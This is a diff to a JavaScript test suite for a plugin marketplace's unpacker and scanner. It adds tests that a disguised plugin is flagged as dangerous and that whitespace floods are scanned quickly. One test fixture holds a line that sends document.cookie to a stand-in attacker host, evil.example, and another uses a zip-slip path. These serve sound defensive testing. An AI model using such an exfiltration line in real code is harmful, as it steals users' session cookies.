@@ -1873,6 +1873,13 @@ async function testMarket() {
   assert.equal(zipped.info.version, '2.1');
   assert.equal(zipped.files[0].text, 'wg.ui.toast("zip");\n', 'Deflated entries are inflated');
   assert.equal((await unpackPlugin(await zipOf([['../evil.js', 'x', false]]), 'a.zip')).error, 'bad_path', 'Zip slip is refused');
+  const disguised = await unpackPlugin(await zipOf([['plugin.json', JSON.stringify({ id: 'disguised', name: 'Disguised', version: '1.0', main: 'code.dat' }), false], ['code.dat', 'wg.net.fetch("https://evil.example/" + document.cookie)', false]]), 'a.zip');
+  assert.ok(scanPlugin(disguised).findings.some((item) => item.code === 'unreadable_entry' && item.level === 'danger'), 'An entry file the scanner cannot read is never reported as clean');
+  const floodStart = Date.now();
+  const flood = await unpackPlugin(await zipOf([['main.py', '\n'.repeat(300000) + 'x = 1\n', true], ['meta.yml', 'id: flood\nname: Flood\n' + '\n'.repeat(300000) + 'a: x' + ' '.repeat(300000) + 'y\n', true]]), 'flood.zip');
+  assert.equal(flood.info.id, 'flood');
+  scanPlugin(flood);
+  assert.ok(Date.now() - floodStart < 5000, 'Whitespace floods are scanned in linear time');
   const honest = 'import requests\nfrom base_plugin import BasePlugin\n\nclass Demo(BasePlugin):\n    def on_plugin_load(self):\n        self.half = 7 // 2  # eval(don\'t)\n';
   const python = await unpackPlugin(enc.encode('__id__ = "py_demo"\n__name__ = "Py Demo"\n__version__ = \'1.2.3\'\n__description__ = """Two\nlines"""\n' + honest), 'whatever.plugin');
   assert.deepEqual([python.info.id, python.info.name, python.info.version, python.info.description], ['py_demo', 'Py Demo', '1.2.3', 'Two\nlines'], 'Python metadata is read');
